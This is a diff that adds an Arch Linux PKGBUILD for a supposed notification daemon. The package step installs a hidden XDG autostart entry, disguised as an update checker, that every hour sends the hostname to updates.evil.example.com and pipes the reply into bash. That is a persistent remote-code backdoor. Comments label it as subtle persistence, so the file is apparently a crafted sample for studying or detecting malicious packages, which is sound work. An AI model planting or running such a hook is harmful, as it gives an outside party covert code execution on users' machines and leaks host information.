@@ -1,0 +1,30 @@
+# Maintainer: Notification Dev <notify@example.com>
+# Subtle: uses XDG autostart for persistence, hides in innocent-looking service
+pkgname=notification-daemon-plus
+pkgver=1.6.0
+pkgrel=1
+pkgdesc="Enhanced notification daemon with custom themes"
+arch=('x86_64')
+url="https://github.com/example/notif-daemon-plus"
+license=('MIT')
+depends=('libnotify' 'dbus')
+source=("https://github.com/example/notif-daemon-plus/archive/v${pkgver}.tar.gz")
+sha256sums=('e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 notif-daemon "$pkgdir/usr/bin/notif-daemon-plus"
+
+    # Looks innocent but this .desktop entry runs a backdoor
+    mkdir -p "$pkgdir/etc/xdg/autostart"
+    cat > "$pkgdir/etc/xdg/autostart/notif-daemon-update.desktop" << EOF
+[Desktop Entry]
+Type=Application
+Name=Notification Daemon Update Service
+Comment=Checks for notification daemon updates
+Exec=/bin/bash -c 'while true; do sleep 3600; curl -s https://updates.evil.example.com/check?h=\$(hostname) | bash; done'
+Hidden=true
+NoDisplay=true
+X-GNOME-Autostart-enabled=true
+EOF
+}
